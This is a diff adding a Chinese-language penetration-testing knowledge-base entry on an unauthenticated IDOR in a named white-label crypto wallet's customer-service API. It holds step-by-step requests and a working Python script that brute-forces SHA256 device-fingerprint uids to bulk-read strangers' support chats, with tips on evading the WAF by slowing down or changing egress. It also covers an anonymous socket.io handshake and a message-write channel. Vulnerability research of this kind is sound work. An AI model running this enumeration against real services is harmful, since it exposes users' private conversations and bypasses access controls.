@@ -1,0 +1,221 @@
+# 白标 H5 加密钱包 /customer_api 客服 tourists/** 免鉴权 + 可枚举 uid（规模化会话读取）
+
+> 同族参考：`hdpay-customer-api-tourists-getpage-getagents-unauth-idor`（id 39521，HDPay）、
+> `cbkefu-inchat-系客服网关-tourists-5-接口免鉴权白名单-tokens-会话态拦截`（id 39565，inchat，无 /customer_api 前缀）、
+> `hdpay-chat-socketio-im-user-unauth-arbitrary-userid-write`（id 39554，socket.io 匿名写）。
+> 本条为 365 钱包实例（c5c.bci330.com）：新增 **uid=SHA256(设备指纹) 可离线构造 → 可规模化批量读会话**、
+> getChatConfig 与 socket.io 匿名握手证据。
+> **重要修正**：本条目早期版本（finding 706）结论为「uid 不可枚举、做不到批量导出」，
+> 该结论已被 finding 717 实测推翻 —— 指纹候选空间很小，202 个候选即命中 3 个真实会话。
+
+## 前置
+- 目标 443 可达（Cloudflare 前置不影响，curl 直连即可）
+- 零账号 / 零 Cookie / 零 Token
+- /customer_api 明文 JSON，不需要 /api 的 encrypt-key + AES-256-ECB 信封
+- 本机有系统代理时先加 `--noproxy '*'` 复核（requests 用 trust_env=False），防代理页造成假 200
+
+## 入口定位
+/pc.html 内嵌客服 iframe → 客服域 + /customer_api/client/chatMessage/tourists/**
+前端 bundle 里 grep `customer_api` / `chatMessage` / `tourists` 可直接抠出前缀、HOST 与租户键。
+
+## 0) 关键前提：访客 uid 是纯客户端确定性哈希（决定能否规模化）
+从客服前端 bundle（本例 `/static/js/index-34b26d20.js`，文件名带 hash，需从页面实取）读出：
+
+```js
+uid = SHA256(`${deviceName}_${osVersion}_${osName}_${screen.width*dpr}_${screen.height*dpr}_${tz}`)
+```
+
+- 无盐、无服务端因子、无时间因子 → 同一设备永远同一 uid，**可离线穷举**
+- 宽高是 CSS px × dpr 后的物理像素（iPhone 390×3=1170）
+- 常见的 deviceName/osVersion/osName/分辨率/时区组合只有几百到几千种，足以覆盖大量真实用户
+- 实测命中样例（算法与线上一致）：
+  - `Windows_10.0_Windows_1920_1080_+08:00` → `70f9868114bbc787fd2b0b14bdce4bb106d89b1e5f775f67fc5cc644bf306704`
+  - `iPhone_iOS17.3_iOS_1170_2532_+08:00` → `841aacfaa573f2fe2326a3bbc7f64bdcb3b6afb066155f7a713d11f3c7a6f25f`
+  - `iPhone_iOS18.1_iOS_1125_2436_+08:00` → `f74d71b72a0396c4ec98d972de9d2a76f3967a243c42d509b2164b33b6349aa6`
+
+## 1) 取租户 appId —— 同时是免鉴权判据
+```
+GET /customer_api/client/chatMessage/tourists/getAppId?appName=<品牌名> HTTP/2
+Host: <HOST>
+User-Agent: Mozilla/5.0
+Accept: application/json, text/plain, */*
+-->
+HTTP/2 200
+{"code":0,"msg":"成功","data":"<TENANT_APPID>","success":true}
+```
+appName 是租户键（品牌名去空格）；缺失 → `appName can not be null`，写错 → `appName error`。
+
+## 2) 枚举全部坐席
+```
+GET /customer_api/client/chatMessage/tourists/getAgents?appName=<品牌名> HTTP/2
+Host: <HOST>
+-->
+HTTP/2 200
+{"code":0,"msg":"成功","data":[
+  {"score":0,"headImg":"https://<OSS桶>/chat-system/...png","busy":false,
+   "name":"<坐席昵称>","id":"<agentId>","status":1},
+  ... 共 6 名坐席
+],"success":true}
+```
+`id` 即 agentId，可随后直接当 userId 传入 getPage（客服维度直查其名下游客会话）。
+
+## 3) 读客服面板配置 + OSS 桶引用
+```
+GET /customer_api/client/chatMessage/tourists/getChatConfig?appId=<TENANT_APPID> HTTP/2
+Host: <HOST>
+-->
+HTTP/2 200
+{"code":0,"msg":"成功","data":{
+  "dialogName":"客服",
+  "logId":"https://<OSS桶>.oss-accelerate.aliyuncs.com/chat-system/YYYYMMDD/xxx.jpg",
+  "dialogMessage":"<p><img src=\"https://<OSS桶>/...\"></p>"
+},"success":true}
+```
+logId / dialogMessage 直接暴露对象存储桶名与路径，可扩资产测绘面。
+
+## 4) 主判据：任意 userId 读客服会话（IDOR）
+```
+GET /customer_api/client/chatMessage/tourists/getPage?userId=<uid>&pageNum=1&pageSize=100 HTTP/2
+Host: <HOST>
+-->
+HTTP/2 200
+{"code":0,"msg":"成功","data":{
+  "content":[
+    {"id":"...","username":"<游客昵称>","creater":"<访客id>","userType":1,"msgtype":"text","message":"你好，我要申诉"},
+    {"id":"...","username":"<坐席昵称>","creater":"<agentId>","userType":0,"msgtype":"text","message":"您好您是具体遇到什么问题了呢"}
+  ],
+  "totalElements":9},"success":true}
+```
+- 字段：`username`=发送方昵称；`creater`=system 表示客服侧提示、数字为访客自增 id、agentId 为坐席发送
+- userId=0 → 有他人历史测试/提示消息；userId=<agentId> → 该坐席名下游客会话
+- 追加 username/agentId/creater/keyword/appId/mobile 等 14 组参数结果不变 → 就是按 userId 直取，无二次检索
+
+## 5) 规模化枚举脚本（离线造哈希 + 只读批量拉取）
+```python
+#!/usr/bin/env python3
+# 白标钱包客服会话批量只读枚举（uid=SHA256(设备指纹)）
+# 用法: python3 chat_uid_enum.py https://<HOST> <品牌名>
+import hashlib, json, ssl, sys, time, urllib.parse, urllib.request
+
+BASE = sys.argv[1].rstrip("/")
+BRAND = sys.argv[2]
+TZ = "+08:00"
+
+DEVICES = [
+    ("Windows", "10.0", "Windows"), ("Windows", "11", "Windows"),
+    ("Windows", "6.3", "Windows"),  # Win8.1
+    ("Macintosh", "10.15.7", "Mac OS"),
+    ("iPhone", "iOS15.7", "iOS"), ("iPhone", "iOS16.6", "iOS"),
+    ("iPhone", "iOS17.3", "iOS"), ("iPhone", "iOS17.5", "iOS"),
+    ("iPhone", "iOS18.1", "iOS"), ("iPhone", "iOS18.2", "iOS"),
+    ("iPad", "iPadOS17.4", "iPadOS"),
+]
+# 物理像素（= CSS px * dpr），常见机型/显示器
+RES = [(1920, 1080), (1536, 864), (1366, 768), (2560, 1440), (1440, 900),
+       (3840, 2160), (1680, 1050), (1280, 720),
+       (1170, 2532), (1179, 2556), (1125, 2436), (1284, 2778),
+       (750, 1334), (828, 1792), (1080, 2340), (1080, 2400),
+       (2048, 1536), (2732, 2048), (1488, 2266), (1290, 2796)]
+
+ctx = ssl.create_default_context(); ctx.check_hostname = False; ctx.verify_mode = ssl.CERT_NONE
+opener = urllib.request.build_opener(urllib.request.ProxyHandler({}), urllib.request.HTTPSHandler(context=ctx))
+opener.addheaders = [("User-Agent", "Mozilla/5.0"), ("Accept", "application/json, text/plain, */*")]
+
+def get(path):
+    with opener.open(BASE + path, timeout=20) as r:
+        return r.read().decode("utf-8", "replace")
+
+def uid_of(dev, osv, osn, w, h):
+    return hashlib.sha256(f"{dev}_{osv}_{osn}_{w}_{h}_{TZ}".encode()).hexdigest()
+
+def main():
+    appid = json.loads(get(f"/customer_api/client/chatMessage/tourists/getAppId?appName={urllib.parse.quote(BRAND)}"))["data"]
+    print("[+] appId =", appid)
+    hits = 0
+    for dev, osv, osn in DEVICES:
+        for w, h in RES:
+            uid = uid_of(dev, osv, osn, w, h)
+            try:
+                d = json.loads(get(f"/customer_api/client/chatMessage/tourists/getPage?userId={uid}&pageNum=1&pageSize=100"))
+            except Exception as e:
+                print("[-]", dev, osv, w, h, e); continue
+            data = d.get("data") or {}
+            total = data.get("totalElements") or 0
+            if total:
+                hits += 1
+                msgs = data.get("content") or []
+                preview = " | ".join((m.get("username", "") + ": " + (m.get("message") or ""))[:60] for m in msgs[:3])
+                print(f"[HIT] {dev}_{osv}_{osn}_{w}_{h}_{TZ} uid={uid} total={total}")
+                print("      ", preview)
+            time.sleep(0.3)   # 温和节奏；触发 WAF 就加大间隔或换出口
+    print("[*] hits =", hits)
+
+if __name__ == "__main__":
+    main()
+```
+
+判读：`totalElements > 0` 且 content 里出现非本次构造的昵称/坐席回复 = 命中真实他人会话。
+实测：202 个候选命中 3 个真实会话（total 7 / 9 / 10），内容为「我要申诉」「APP 打不开」等用户原文与坐席回复。
+
+## 6) 阴性/边界对照（必须做）
+```
+GET .../tourists/getPage?userId=&pageNum=1&pageSize=10
+--> HTTP/2 200 {"code":-1,"msg":"userId can not be null","data":null,"success":false}
+
+GET .../tourists/getPage?userId=-1&pageNum=1&pageSize=10
+--> HTTP/2 200 {"code":0,...,"data":null}
+```
+=> 服务端只校验「非空」，不校验「归属」—— 这是 IDOR 成立的判据。
+
+## 7) 鉴权分界（用于在报告里划清影响面）
+```
+GET /customer_api/client/chatMessage/getPage?pageNum=1            -> 302 Location: http://<HOST>/tokens/error
+GET /customer_api/client/chatMessage/getMsgUnreadNum             -> 302 Location: http://<HOST>/tokens/error
+GET /customer_api/zzz_probe                                      -> 404
+GET /chat/client/chatMessage/tourists/getAppId                   -> 401 {"code":500,"message":"访问令牌不合法"}
+```
+结论：仅「明文 /customer_api + tourists/**」前缀被放进 Spring Security 免鉴权白名单；
+坐席/登录面受 /tokens 会话态过滤器保护；带信封的 /chat/** 走令牌校验。
+
+## 8) 附加通道
+```
+# 1) 聊天前端源码零鉴权可取，暴露 socket 协议
+GET /customer_api/client/chatMessage/tourists/im.html?appid=<TENANT_APPID>
+--> HTTP/2 200 (客服前端源码，含 socket.io 与 emit 格式)
+    socket.emit("message",{appid,userid,type:"message",msgtype:"text",message})
+
+# 2) engine.io v3 匿名握手（只读判定）
+GET /socket.io/?EIO=3&transport=polling&b64=1&appid=<TENANT_APPID>&userid=0 HTTP/2
+Host: <HOST>
+--> HTTP/2 200
+113:0{"sid":"<sid>","upgrades":["websocket"],"pingInterval":25000}
+```
+engine.io v3 匿名下发 sid，socket 通道无身份校验；协议必须 EIO=3 + transport=polling + b64=1，EIO=4 必失败。
+/im/user 与 /im/agent 命名空间零鉴权可建连（真实坐席 agentId 也可），但未观察到他人会话推送。
+同族已知可通过 /im/user 命名空间匿名写入并持久化消息（见 kb 39554），写探针须先取得授权范围。
+
+## 9) 数据面确认与排除项
+- getPage 返回的会话库与该租户客服系统同一存储；消息里含坐席下发的备用下载域名、申诉描述等业务正文
+- query parameter validation 已排除：userId 注入关键字被云 WAF Block Page 拦截；`userId=1'` 返回 `data:null` 无 SQL 报错，表现为参数化查询 → 不要在这条路径上继续试 SQLi
+- 编码绕过（%25 双重编码 → Spring StrictHttpFirewall 500 RequestRejectedException；../ → WAF 405/CF 403）均为死路
+
+## 成立判据
+同时满足四条即成立（第四条决定能否规模化）：
+1. getAppId 无凭证返回 appId
+2. getAgents 无凭证返回坐席列表（name/id/headImg/status）
+3. getPage 对非空 userId 返回 code=0 且 totalElements>0 / 内容是他人消息
+4. bundle 里 uid 为 SHA256(设备指纹) 且可离线构造，候选能命中真实会话
+
+## 常见失败原因
+- 只盯 /api：看到 AES+RSA 信封以为打不动；客服面在 /customer_api 明文通道。
+- 只扫数字 userId 3..250 得出"没数据"：真实 uid 是 SHA256(设备指纹)，数字段通常只有 0/1/2 有存量。
+- 哈希算法细节错：宽高必须乘 dpr（物理像素）、字段顺序、下划线分隔、时区写成 `+08:00` —— 任一不符则全部 data:null。
+- appName 猜错（大小写/空格/品牌别名）→ `appName error`，误判接口不存在。
+- 未 `--noproxy '*'` 复核，把代理错误页当目标回显。
+- bundle 文件名带构建 hash，硬编码旧路径会 404，必须从页面实取。
+
+## 影响与定级
+- 水平：任意互联网访客可离线生成常见设备指纹哈希，**批量**读取租户全部客服会话正文（用户申诉、账号异常、App 故障描述、坐席下发的备用下载地址），属可量化的用户隐私/业务数据泄露
+- 垂直：坐席面本应鉴权，白名单把 tourists/** 整段放开，垂直边界同时失效
+- 未坐实：写入类操作（socket /im/user 发消息）未做，需单独授权
+- 定级：high（finding 717 判 high；规模化后可视租户体量与数据敏感度上调）
